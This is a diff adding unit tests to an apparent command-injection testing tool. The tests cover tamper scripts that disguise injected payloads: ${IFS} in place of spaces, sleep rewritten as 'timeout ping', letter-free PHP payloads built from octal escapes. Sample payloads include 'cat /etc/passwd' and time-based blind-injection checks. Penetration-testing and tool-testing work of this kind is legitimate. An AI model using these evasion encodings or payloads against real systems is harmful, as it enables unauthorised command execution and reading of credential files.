@@ -15,6 +15,7 @@ For more see the file 'readme/COPYING' for copying permission.
 
 import os
 import re
+import shutil
 import subprocess
 import inspect
 import importlib
@@ -574,6 +575,27 @@ class NashornParsesWhatItIsSent(unittest.TestCase):
     tampered = self._tamper(grammar.halt("1==2"))
     self.assertIn("function(){throw new Error()}", tampered)
 
+  def test_every_module_member_the_grammar_calls_is_one_the_shim_answers(self):
+    # Read off what the grammar writes, so a member it starts calling is caught here rather than on the target.
+    import re
+    from src.tamper.eval.javascript import nashornexec
+    grammar = settings.EVAL_GRAMMAR
+    written = [grammar.run("id"), grammar.read_file("/etc/passwd"), grammar.delay(5, "1==1")]
+    written += [grammar.execution_prefix(function) for function in grammar.EXECUTION_FUNCTIONS_LVL3]
+    called = set(re.findall(r'require\("(\w+)"\)\.(\w+)', "".join(written)))
+    self.assertTrue(called)
+    for module, member in sorted(called):
+      answered = nashornexec._SHIM.split('m=="' + module + '")return{', 1)
+      self.assertEqual(2, len(answered), "no stand-in for the module '" + module + "'")
+      answered = answered[1].split('if(m==', 1)[0]
+      self.assertRegex(answered, r'(?:^|[{,])' + member + ':', "'" + module + "." + member + "' is called but not answered")
+
+  def test_spawnsync_answers_with_what_the_grammar_reads_off_it(self):
+    # Read as '.stdout' in Node, so an answer handing back the output itself is read as nothing.
+    from src.tamper.eval.javascript import nashornexec
+    self.assertIn(".stdout.toString()", settings.EVAL_GRAMMAR.run("id"))
+    self.assertIn("spawnSync:function(c){return{stdout:", nashornexec._SHIM)
+
 class TheOperatorHandsOnTheCommandItWasGiven(unittest.TestCase):
   """
   Where a tamper script is in effect, the PHP and Ruby grammars run a command through the backtick
@@ -989,6 +1011,101 @@ class IfsIsNotASeparatorInEvaluatedCode(unittest.TestCase):
     self.assertFalse(space2ifs.dependencies())
 
 
+class IfsIsNotWrittenIntoAnInterpretersProgram(unittest.TestCase):
+  """
+  With '--interpreter' the spaces inside the interpreter's own program were rewritten as '${IFS}' too:
+  detection passed and every read failed. The script is refused before the first request, the way the
+  backtick script is, and the substitute it set goes with it.
+  """
+  def setUp(self):
+    from src.core.parse import cmdline as menu
+    self.menu = menu
+    self._state = (menu.options.tamper, menu.options.eval_sink, menu.options.interpreter, list(settings.WHITESPACES),
+                   list(settings.MULTI_ENCODED_PAYLOAD), settings.TARGET_OS, settings.EVAL_BASED_STATE, dict(settings.TAMPER_SCRIPTS))
+    settings.TARGET_OS, settings.EVAL_BASED_STATE = settings.OS.UNIX, None
+    menu.options.eval_sink = None
+
+  def tearDown(self):
+    (self.menu.options.tamper, self.menu.options.eval_sink, self.menu.options.interpreter, settings.WHITESPACES,
+     settings.MULTI_ENCODED_PAYLOAD, settings.TARGET_OS, settings.EVAL_BASED_STATE, tampers) = self._state
+    settings.TAMPER_SCRIPTS.clear()
+    settings.TAMPER_SCRIPTS.update(tampers)
+
+  def test_the_script_is_refused_with_an_interpreter_and_takes_its_substitute_back(self):
+    from src.tamper.whitespace.posix import space2ifs
+    self.menu.options.interpreter = "python"
+    settings.WHITESPACES = ["${IFS}"]
+    self.assertIn("--interpreter", space2ifs.dependencies())
+    self.assertEqual([settings.SINGLE_WHITESPACE], settings.WHITESPACES)
+
+  def test_a_named_script_settles_nothing_with_an_interpreter(self):
+    import io, contextlib
+    from src.core.controller import checks
+    self.menu.options.interpreter, self.menu.options.tamper = "python", "space2ifs"
+    settings.WHITESPACES, settings.MULTI_ENCODED_PAYLOAD = [settings.SINGLE_WHITESPACE], []
+    said = io.StringIO()
+    with contextlib.redirect_stdout(said):
+      checks.tamper_scripts(stored_tamper_scripts=True)
+    self.assertEqual([settings.SINGLE_WHITESPACE], settings.WHITESPACES)
+    self.assertNotIn("space2ifs", settings.MULTI_ENCODED_PAYLOAD)
+
+  def test_each_is_still_taken_on_its_own(self):
+    from src.tamper.whitespace.posix import space2ifs
+    self.menu.options.interpreter = None
+    self.assertFalse(space2ifs.dependencies())
+
+
+class ADelayWrittenWithTimeoutEndsAsSleepDid(unittest.TestCase):
+  """
+  A delay of none became a bare 'timeout', a usage error that stopped the chain before the delay was
+  ever reached; and 'timeout' ends every wait it cuts short with 124, which skipped what a '&&' chained
+  after it. A delay of none is a command that succeeds at once, and the others are negated to 0.
+  """
+  def setUp(self):
+    self._state = (settings.TARGET_OS, settings.TIME_RELATED_ATTACK, settings.CMD_SUB_PREFIX, settings.CMD_SUB_SUFFIX)
+    settings.TARGET_OS, settings.TIME_RELATED_ATTACK = settings.OS.UNIX, True
+
+  def tearDown(self):
+    settings.TARGET_OS, settings.TIME_RELATED_ATTACK, settings.CMD_SUB_PREFIX, settings.CMD_SUB_SUFFIX = self._state
+
+  def _tamper(self, payload):
+    from src.tamper.timing.generic import sleep2timeout
+    return sleep2timeout.tamper(payload)
+
+  def test_a_delay_of_none_is_never_a_bare_timeout(self):
+    self.assertEqual("&true&&[ 1 ]&&! timeout 5 ping localhost&&:", self._tamper("&sleep 0&&[ 1 ]&&sleep 5&&:"))
+
+  def test_the_last_command_of_a_pipeline_is_not_negated(self):
+    self.assertEqual("|[ 6 -ne 6 ]||true|timeout 5 ping localhost", self._tamper("|[ 6 -ne 6 ]||sleep 0|sleep 5"))
+
+  def test_a_scaled_delay_is_negated_too(self):
+    self.assertEqual(";! timeout $((5*(6==${#X}))).01 ping localhost;", self._tamper(";sleep $((5*(6==${#X})));"))
+
+  def test_the_negation_keeps_a_gap_the_shell_reads_under_ifs(self):
+    from src.core.controller import checks
+    written = checks.tamper_outside_quoted_text(self._tamper(";sleep 10;"), lambda part: checks.tamper_blanks(part, "${IFS}"))
+    self.assertEqual(";!\ttimeout${IFS}10${IFS}ping${IFS}localhost;", written)
+
+  @unittest.skipUnless(os.path.exists("/bin/sh") and shutil.which("timeout") and shutil.which("ping"), "needs sh, timeout and ping")
+  def test_a_chain_after_the_delay_still_runs(self):
+    import time, tempfile
+    from src.core.techniques.time_based import tb_payloads
+    from src.core.techniques.tempfile_based import tfb_payloads
+    settings.CMD_SUB_PREFIX = settings.CMD_SUB_SUFFIX = settings.BACKTICK_SUBSTITUTION
+    work = tempfile.mkdtemp(prefix="commix-timeout-")
+    self.addCleanup(shutil.rmtree, work, True)
+    target = os.path.join(work, "o.txt")
+    def run(payload):
+      started = time.time()
+      subprocess.run(["/bin/sh", "-c", "echo 127.0.0.1" + self._tamper(payload)], cwd=work, stdout=subprocess.PIPE, stderr=subprocess.DEVNULL, timeout=30)
+      return time.time() - started
+    self.assertGreaterEqual(run(tb_payloads.decision("&&", "QZTAGX", 6, 1, "GET")), 0.9)
+    self.assertLess(run(tb_payloads.decision("&&", "QZTAGX", 7, 1, "GET")), 0.6)
+    self.assertGreaterEqual(run(tfb_payloads.cmd_execution("&&", "printf abc", 3, target, 1, "GET")), 0.9)
+    with open(target) as handle:
+      self.assertEqual(["97", "98", "99"], handle.read().split())
+
+
 class AScriptThatCannotBeImportedEndsTheRun(unittest.TestCase):
   """
   A script announced as loaded and then left out, because it failed to import, tests the target
@@ -1075,3 +1192,80 @@ class TheTamperOrderIsAskedOnlyOfWhatTheUserNamed(unittest.TestCase):
       self.checks.tamper_scripts(False)
     self.assertEqual(1, len(self.asked))
     self.assertEqual(["backticks", "space2htab"], settings.MULTI_ENCODED_PAYLOAD)
+
+
+class ACommandWithNoLettersIsReadBackByPhpAsItWas(unittest.TestCase):
+  """
+  The letters of a backtick-run command were written as octal escapes and then escaped again for the
+  operator, so PHP read each escape as a backslash and three digits and the shell ran digits: no
+  payload of the script ever reached the target as a command.
+  """
+  def setUp(self):
+    self.grammar = settings.EVAL_GRAMMAR
+    settings.EVAL_GRAMMAR = importlib.import_module("src.core.eval.grammars.php")
+
+  def tearDown(self):
+    settings.EVAL_GRAMMAR = self.grammar
+
+  # What PHP hands the shell from a backtick string: the escapes of a double-quoted string decoded.
+  def _read_by_php(self, text):
+    return re.sub(r"\\([0-7]{1,3}|.)", lambda _: chr(int(_.group(1), 8)) if _.group(1)[0] in "01234567" else _.group(1), text)
+
+  def test_the_shell_gets_the_command_and_the_request_no_letter(self):
+    from src.tamper.eval.php import phpnoletters
+    for command in ("echo ABC", "printf %s\\40 X$((1+2))", "cat /etc/passwd"):
+      with self.subTest(command=command):
+        tampered = phpnoletters.tamper("___.`" + settings.EVAL_GRAMMAR.backticked(command) + "`")
+        self.assertIsNone(re.search(r"[A-Za-z]", tampered), tampered)
+        inside = re.search(r"`((?:[^`\\]|\\.)*)`", tampered).group(1)
+        self.assertEqual(command, self._read_by_php(inside))
+
+  def test_a_boolean_question_keeps_no_letter(self):
+    from src.tamper.eval.php import phpnoletters
+    # The shape the boolean read asks a length with, its 'chr(10)' a call like the ones around it.
+    tampered = phpnoletters.tamper("___${exec(((strlen(rtrim(`echo ABC`, chr(10)))==3)?\"\":exit()))}")
+    self.assertIsNone(re.search(r"[A-Za-z]", tampered), tampered)
+
+  def test_an_escaped_backtick_of_the_command_does_not_end_it(self):
+    from src.tamper.eval.php import phpnoletters
+    tampered = phpnoletters.tamper("___.[exec(`echo \\` X)`)]")
+    self.assertIsNone(re.search(r"[A-Za-z]", tampered), tampered)
+    # The call closes after the command, not at the ')' the command prints.
+    self.assertTrue(tampered.endswith("`)][1]]"), tampered)
+
+
+class ThePrintIsEndedOnlyWhereAStatementCanBe(unittest.TestCase):
+  """
+  The rebuilt print ended with ';' everywhere, which is a statement's end - inside an expression that
+  end came before the expression was finished, and PHP refused the whole payload.
+  """
+  def setUp(self):
+    self.grammar = settings.EVAL_GRAMMAR
+    settings.EVAL_GRAMMAR = importlib.import_module("src.core.eval.grammars.php")
+
+  def tearDown(self):
+    settings.EVAL_GRAMMAR = self.grammar
+
+  def _tampered(self, before, after):
+    from src.tamper.eval.php import phpnoletters
+    from src.core.eval.payloads import classic
+    return phpnoletters.tamper(before + classic.cmd_execution("", "TAGX", "echo HI") + after)
+
+  def test_an_expression_is_not_ended_by_a_semicolon(self):
+    for before, after in (("{${", "}}"), ("'.", ".'"), (".", "."), ("\".", "\"."), ("", ".")):
+      with self.subTest(before=before, after=after):
+        tampered = self._tampered(before, after)
+        self.assertFalse(tampered.endswith(";" + after), tampered)
+        self.assertNotIn(";" + after, tampered)
+
+  def test_a_bare_statement_is_still_ended_by_a_semicolon(self):
+    from src.tamper.eval.php import phpnoletters
+    tampered = phpnoletters.tamper(settings.EVAL_GRAMMAR.print_statement("", ["echo ABC"]))
+    self.assertTrue(tampered.endswith(";") or tampered.endswith("));"), tampered)
+    self.assertNotIn(")\n;", tampered)
+
+  def test_a_statement_with_a_separator_keeps_its_semicolon(self):
+    from src.tamper.eval.php import phpnoletters
+    from src.core.eval.payloads import classic
+    tampered = phpnoletters.tamper(classic.cmd_execution(";", "TAGX", "echo HI"))
+    self.assertTrue(tampered.endswith("][1];;"), tampered)
